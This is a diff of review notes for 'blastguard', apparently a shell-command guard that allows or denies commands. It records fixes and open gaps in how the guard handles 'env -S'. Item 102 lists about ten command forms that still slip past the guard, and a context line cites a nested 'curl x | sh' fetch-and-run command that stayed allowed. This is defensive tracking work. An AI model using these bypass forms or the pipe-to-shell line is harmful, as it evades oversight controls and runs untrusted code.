@@ -193,6 +193,10 @@ Update 2026-12-22 (2): pushed 2566178e8 (blastguard 0.2.1889), reviews eff8 + 25
 99. (review eff8 F3, UNVERIFIED, residual of 55) env -S with undetermined operand (`env -S "$X"`, `env -S 'ls' $Y`, unterminated quote) and nested `env -S 'bash -c "curl x | sh"'` stay allow (same before/after).
 100. (review eff8 F2, p3) privilege-env-split-string rule is dormant (decision=deny, reason now says judged by contents) -- remove or re-describe the rule.
 101. (review eff8 F5, p3) lib test scope::...candidate_inside_git_work_tree_panics_naming_it fails when the checkout lives under /private/tmp (same before/after); not checked in the real path.
+Update 2026-12-22 (3): items 99 and 100 handled in 98f2c7b43 (blastguard 0.2.1891, review 98f2 push, canary rollout). env -S with an undetermined operand is now Deny 「実行内容が決まらない」; determined content is judged recursively. Item 100: privilege-env-split-string kept (pinned by tests/privilege_rules_migrated_red_20261202.rs:104).
+102. (review 98f2 F2, medium, pre-existing) env -S forms NOT recognised as split still Allow: `env -S"$X"`, `env -S$X`, `env --split-string="$X"`, `env -vS"$X"`, `env -- -S "$X"`, `command env -S "$X"`, `nice env -S "$X"`, `exec env -S "$X"`, `env env -S "$X"`, `env $F -S "$X"`. A non-literal word before -S makes the reader return NotSplit; making it Undetermined would also deny `env FOO="$HOME" cargo test` (design choice).
+103. (review 98f2 F1, p3 over-refusal, fail-closed) `env -S 'echo $HOME'` moved allow -> deny (env -S expands ${VAR} itself); harmless content nested 5+ levels of env -S is now Deny (depth bound 3).
+104. (RED author 2b931af6f) `bash -c 'ls "unterminated'` is Allow.
 Left: env_exec_vars_followup red, p3 over-refusals (36, 45, 52, 63, 64, 65, 81, 83, 86, 88, 91, 92, 94, 96), 99, 100, 101, residues of 89.'''
 created_at = 1797676908
 updated_at = 1797885589
